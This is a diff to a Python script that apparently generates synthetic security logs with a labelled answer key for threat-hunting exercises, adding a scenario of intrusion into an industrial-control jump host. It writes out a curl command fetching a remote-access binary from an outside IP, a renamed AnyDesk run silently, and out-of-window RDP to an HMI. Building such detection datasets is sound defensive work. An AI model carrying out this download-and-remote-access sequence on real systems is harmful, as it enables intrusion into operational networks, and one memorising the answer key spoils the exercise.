@@ -81,7 +81,7 @@ PS = SYS32 + r"\WindowsPowerShell\v1.0\powershell.exe"
 proc_events, reg_events, net_events, sec_events = [], [], [], []
 file_events = []
 signin_events, audit_events, linux_events, dns_events = [], [], [], []
-truth = {f"HL-{n:04d}": {"malicious": [], "benign_match": []} for n in range(1, 21)}
+truth = {f"HL-{n:04d}": {"malicious": [], "benign_match": []} for n in (*range(1, 21), 22)}
 
 
 def ts(day, hh, mm, ss=None):
@@ -610,6 +610,33 @@ mbx(ts(1, 8, 40), "New-InboxRule", "admin_rgomez", OFFICE_IP, "Name=Leave delega
 mbx(ts(3, 13, 5), "Set-InboxRule", "user03", OFFICE_IP, "Name=Mailing lists; DeleteMessage=True",
     tags=[("HL-0020", B, "Owner's own auto-clean rule for mailing-list noise from office egress, no external forwarding")])
 mbx(ts(4, 9, 0), "New-InboxRule", "user05", OFFICE_IP, "Name=Newsletters; MoveToFolder=Newsletters")
+
+# --------------------------------------------------------------------------- v1.6: OT jump host (HL-0022)
+# Appended after v1.4 and v1.5. Process events on the jump host only; the OT HMI is not in HOSTS, so the random
+# host draws above are unchanged. Malicious: remote-access tool dropped by curl, then RDP to the HMI out of window.
+OT_HMI = {"OT-HMI-01": "10.20.1.10"}   # OT-adjacent HMI, reached only through the jump host
+JMP = "JMP-ADM-01"
+RAT_DIR = r"C:\ProgramData\Microsoft\Crypto"
+MSTSC = SYS32 + r"\mstsc.exe"
+SCREENCONNECT = r"C:\Program Files (x86)\ScreenConnect Client (7c2d1e0a)\ScreenConnect.WindowsClient.exe"
+
+proc(ts(3, 2, 14, 0), JMP, SYS32 + r"\curl.exe",
+     f"curl.exe -o {RAT_DIR}\\rdsvc.exe https://203.0.113.80/ad.exe", r"C:\Windows\System32\cmd.exe",
+     user=f"{DOMAIN}\\admin_rgomez", ofn="curl.exe",
+     tags=[("HL-0022", M, "curl pulls a remote-access binary onto the jump host from an unapproved host at 02:14 UTC")])
+proc(ts(3, 2, 15, 30), JMP, f"{RAT_DIR}\\rdsvc.exe", f"{RAT_DIR}\\rdsvc.exe --silent", r"C:\Windows\System32\cmd.exe",
+     user=f"{DOMAIN}\\admin_rgomez", ofn="AnyDesk.exe", desc="AnyDesk",
+     tags=[("HL-0022", M, "Renamed AnyDesk binary (original filename kept) started from ProgramData, unattended mode")])
+proc(ts(3, 2, 40, 0), JMP, MSTSC, f"mstsc.exe /v:{OT_HMI['OT-HMI-01']} /f", f"{RAT_DIR}\\rdsvc.exe",
+     user=f"{DOMAIN}\\admin_rgomez", ofn="mstsc.exe", desc="Remote Desktop Connection",
+     tags=[("HL-0022", M, "RDP from the jump host into the OT HMI at 02:40 UTC, outside the maintenance window, no change record")])
+proc(ts(1, 10, 5, 0), JMP, SCREENCONNECT, "ScreenConnect.WindowsClient.exe", r"C:\Windows\System32\services.exe",
+     user=f"{DOMAIN}\\svc_vendor", ofn="ScreenConnect.WindowsClient.exe", desc="ScreenConnect Client",
+     tags=[("HL-0022", B, "Scheduled vendor maintenance session via ScreenConnect (change CHG-2261, window Monday 10:00 to 12:00)")])
+proc(ts(1, 10, 20, 0), JMP, MSTSC, f"mstsc.exe /v:{OT_HMI['OT-HMI-01']}", r"C:\Windows\explorer.exe",
+     user=f"{DOMAIN}\\admin_tlee", ofn="mstsc.exe", desc="Remote Desktop Connection",
+     tags=[("HL-0022", B, "Approved RDP to the OT HMI by the controls engineer inside the maintenance window (CHG-2263)")])
+
 
 # --------------------------------------------------------------------------- write outputs
 def iso(t):
